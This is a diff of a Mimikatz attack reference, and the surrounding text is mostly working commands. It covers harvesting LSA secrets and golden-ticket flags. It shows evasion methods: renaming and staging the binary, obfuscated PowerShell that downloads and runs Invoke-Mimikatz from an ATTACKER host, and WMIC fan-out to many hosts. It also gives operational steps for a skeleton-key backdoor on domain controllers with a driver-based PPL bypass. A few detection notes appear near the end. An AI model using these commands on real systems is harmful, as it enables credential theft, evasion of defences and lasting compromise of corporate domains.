@@ -118,6 +118,7 @@ lsadump::secrets
 ```
 
 **High-value LSA secrets:**
+
 - `_SC_*` — service account passwords
 - `DPAPI_SYSTEM` — DPAPI system key for decrypting user DPAPI blobs
 - `$MACHINE.ACC` — machine account NT hash (useful for Kerberos auth)
@@ -243,6 +244,7 @@ kerberos::golden /user:administrator /domain:corp.local /sid:S-1-5-21-... /krbtg
 ```
 
 **Key flags:**
+
 - `/id:500` — RID 500 = built-in administrator
 - `/groups:512,513,518,519,520` — add to DA/EA/Schema Admin groups
 - `/ptt` — inject immediately; omit to save file
@@ -444,13 +446,16 @@ sekurlsa::logonpasswords
 Signature detections that key on the `mimikatz.exe` filename or the literal `sekurlsa::logonpasswords` string are trivially bypassed. Patterns seen by CrowdStrike OverWatch:
 
 **1. Rename the binary + stage under trusted path**
+
 ```cmd
 copy mimikatz.exe C:\ProgramData\p.exe
 C:\ProgramData\p.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
 ```
+
 Staging paths seen in the wild: `C:\ProgramData\p.exe`, `C:\Windows\Security\mnl.exe`. Combine with `log outfile.txt` when running via SCM/WMI (no console attached).
 
 **2. Batch-file lifecycle (copy → run → collect → cleanup)**
+
 ```cmd
 @echo off
 copy \\SHARE\p.exe C:\Windows\Temp\p.exe >nul
@@ -460,12 +465,15 @@ del /f C:\Windows\Temp\p.exe C:\Windows\Temp\o.txt
 ```
 
 **3. PowerShell backtick obfuscation (defeats naive cmdline regex)**
+
 ```powershell
 powershell -ep Bypass -NoP -NonI -NoLogo -c "IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER/Invoke-Mimikatz.ps1'); Invoke-Mimikatz -Command 'privilege::debug` sekurlsa`::`logonpasswords `exit'"
 ```
+
 Backticks split `sekurlsa::logonpasswords` at the string-scan layer; PowerShell reassembles it before execution. Same works with `'s'+'ekurlsa'` concatenation.
 
 **4. WMIC remote push (fan out to many hosts)**
+
 ```cmd
 wmic /NODE:"TARGET" /USER:"DOMAIN\admin" /PASSWORD:"pw" process call create ^
   "cmd.exe /c (C:\Windows\Security\mnl.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\" > C:\Windows\Security\out.txt) >> C:\Windows\Temp\t.txt"
@@ -473,6 +481,7 @@ wmic /NODE:"TARGET" /USER:"DOMAIN\admin" /PASSWORD:"pw" process call create ^
 # Fan-out from a list
 for /F %h in (hosts.txt) do wmic /NODE:%h /USER:... process call create "cmd.exe /c ..."
 ```
+
 `wmic` is deprecated on Win11 24H2+ — use `Invoke-CimMethod -ClassName Win32_Process -MethodName Create` on modern targets.
 
 **5. Custom forks with renamed modules/commands**
@@ -512,9 +521,11 @@ dir \\dc.corp.local\c$ /user:corp.local\administrator   # prompt → mimikatz
 ```
 
 **Operational notes**:
+
 - **Push to every DC in the site.** Skeleton key does not replicate; users hitting an unpatched DC authenticate normally and the backdoor won't trigger.
 - **Server 2019 confirmed working. Server 2022 and later may fail** if AES-only Kerberos is enforced (skeleton downgrades to RC4).
 - **PPL bypass first** if LSASS runs as PPL (Win10/Server 2016+ with `RunAsPPL=1`):
+
   ```
   privilege::debug
   !+                                        # load mimidrv.sys
@@ -522,14 +533,18 @@ dir \\dc.corp.local\c$ /user:corp.local\administrator   # prompt → mimikatz
   misc::skeleton
   !-                                        # unload driver
   ```
+
 - **Custom master password** is not supported by stock `misc::skeleton` — the default `mimikatz` string is hardcoded. Forks exist that change it.
 
 **Detection vectors**:
+
 - Kerberos Event 4769 with RC4 encryption for accounts normally using AES.
 - Kernel driver install (`mimidrv.sys`) — Event 7045 with service name matching `mimidrv`:
+
   ```powershell
   Get-WinEvent -FilterHashtable @{Logname='System';ID=7045} | ?{$_.Message -like '*mimidrv*'}
   ```
+
 - LSASS memory tampering signatures (EDR-specific).
 
 **Cleanup**: reboot the DC. There is no in-mimikatz "unpatch" command; the patch is memory-only.
